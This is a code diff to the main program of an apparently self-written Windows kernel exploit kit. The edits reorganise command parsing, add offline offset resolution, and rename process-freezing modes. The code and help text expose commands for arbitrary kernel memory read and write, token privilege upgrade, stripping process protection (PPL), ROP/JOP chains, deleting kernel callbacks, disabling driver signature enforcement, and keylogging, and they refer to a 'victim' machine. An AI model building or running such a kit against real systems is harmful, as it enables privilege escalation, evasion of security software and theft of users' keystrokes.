@@ -1,6 +1,8 @@
 #include <iostream>
 #include <string>
 #include "kit.h"
+#include <sstream>
+
 using namespace std;
 void displayhelp();
 Kit* ExploitKit = nullptr;
@@ -15,9 +17,14 @@ int main(int argc, char** argv) {
 
     bool interactive = (argc < 2);
 
-    if (!ExploitKit->InitBase()) {
+    if (!ExploitKit->initoffset('b')) { // b for base
         printf("offsets init failed, likely missing the attached dlls.\n");
-        return 1;
+        printf("Would you like to attempt to resolve the offsets offline? Would reccomned running in test mode to ensure they are correct with a pc on the same build as the victim.\n 1 for yes, 0 for no.\n");
+        printf("WHENEVER you use offline pattern scanning, you ARE in expiremental mode, please just use the DLL's first and online resolving. They are included in releases on github. \n");
+        int answer;
+        cin >> answer;
+        if (answer == 1)ExploitKit->TestPatternScanning('b'); //b for base
+        else return 1;
     }
     string s1, s2, s3;
     char* fake_argv[4];
@@ -27,19 +34,20 @@ int main(int argc, char** argv) {
 
     do {
         if (interactive) {
-  //simple interactive swich bc in lazy lol
-            cin >> s1;  //i know, i know, it handles pointers good tho
-            if (s1 == "write") {
-                cin >> s2 >> s3;
-                argc = 4;
-            }
-            else if (s1 == "read" || s1 == "hide" || s1 == "upgrade" || s1 == "upaddr" || s1 == "unhide") {
-                cin >> s2;
-                argc = 3;
-            }
-            else {
-                argc = 2; //everything else. 
-            }
+            string line;
+            // remove newlines
+            if (cin.peek() == '\n') cin.ignore();
+            getline(cin, line);
+
+            stringstream ss(line);
+            ss >> s1 >> s2 >> s3;
+            //extract the words for the line
+
+            // dumb way of setting argc lol
+            if (!s3.empty()) argc = 4;
+            else if (!s2.empty()) argc = 3;
+            else argc = 2;
+             //assign them to argv variables
             fake_argv[1] = (char*)s1.c_str();
             fake_argv[2] = (char*)s2.c_str();
             fake_argv[3] = (char*)s3.c_str();
@@ -54,7 +62,7 @@ int main(int argc, char** argv) {
 
         string mode = argv[1];
         if (mode == "dummy") {
-            ExploitKit->InitRop();
+            ExploitKit->initoffset('r');
             ExploitKit->setuprop();
         }
 
@@ -77,16 +85,14 @@ int main(int argc, char** argv) {
         else if (mode == "upgrade" && argc == 3) {
             int pid = stoi(argv[2]);
             ExploitKit->tokenupgrader(pid);
-            return 0;
         }
 
         else if (mode == "upaddr" && argc == 3) {
             UINT64 addr = stoull(argv[2], nullptr, 16);
             ExploitKit->tokenupgradebyaddr(addr);
-            return 0;
         }
 
-        else if (mode == "read") {
+        else if (mode == "read" && argc == 3) {
             uint64_t addr = stoull(argv[2], nullptr, 16);
             uint8_t buf[64] = { 0 };
             driver.Read((UINT64*)&buf, addr, sizeof(buf));
@@ -102,24 +108,24 @@ int main(int argc, char** argv) {
             driver.Write(addr, val);
             printf("[+] Wrote %llx to %llx\n", val, addr);
         }
-        else if (mode == "ppl") {
+        else if (mode == "ppl" && argc == 3) {
             UINT64 pid = stoi(argv[2]);
             ExploitKit->removeppl(pid);
         }
-        else if (mode == "freeze") {
+        else if (mode == "freeze" && argc == 3) {
             UINT64 pid = stoi(argv[2]);
             ExploitKit->FreezeProcess(pid);
         }
-        else if (mode == "unfreeze") {
+        else if (mode == "unfreeze"&& argc == 3) {
             UINT64 pid = stoi(argv[2]);
             ExploitKit->UnfreezeProcess(pid);
         }
-        else if (mode == "jop") { //this one spawns a zombie process, so i need this. dont do this on a network drive!
+        else if (mode == "zjop" && argc == 3) { //this one spawns a zombie process, so i need this. dont do this on a network drive!
             argv[1] = (char*)"bot";
             driver.CleanUp();
             _execv(argv[0], argv);
         }
-        else if (mode == "bot") {
+        else if (mode == "jop"&& argc == 3) {
             DWORD pid = stoi(argv[2]);
             UINT64 target = ExploitKit->getprocessbypid(pid);
             ExploitKit->setupjop(target);
@@ -131,7 +137,11 @@ int main(int argc, char** argv) {
             ExploitKit->removecallback();
         }
         else if (mode == "dse") {
-            ExploitKit->InitDSE();
+            printf("Would you like to resolve this structure with reliable online methods or unreliable offline methods? \n 0 for online, 1 for offline. \n");
+            int choice;
+            cin >> choice;
+            if (choice == 0) ExploitKit->initoffset('d');
+            if (choice == 1) ExploitKit->TestPatternScanning('d'); 
             ExploitKit->DisableDSE();
         }
         else if (mode == "exit") {
@@ -140,6 +150,9 @@ int main(int argc, char** argv) {
         }
         else if (mode == "help") {
             displayhelp();
+        }
+        else if (mode == "test") {
+            ExploitKit->TestPatternScanning('b'); // b for base
         }
     } while (interactive);
 
@@ -159,7 +172,7 @@ void displayhelp() {
     printf(" freeze pid. Executes a syscall via remapping to freeze a pid.\n");
     printf(" unfreeze pid. Executes a syscall via remapping to unfreeze a pid.\n");
     printf(" jop pid. Executes a jop chain to freeze a pid. Can be edited in jop.cpp. This will crash this process.  \n");
-    printf(" bot pid. Intended to be called by jop so your current process does not end. But if jop isn't working, use this. \n");
+    printf(" zjop pid. since jop freezes, this opens a new zombie process to call jop. Does not function without online resolving. \n");
     printf(" key. Starts keylogg monitoring. Works on proxmox keyboard, not sure about usb?  \n");
     printf(" callback. Deletes kernel callbacks.   \n");
     printf(" dse. Disabled driver signing enforecement. \n");
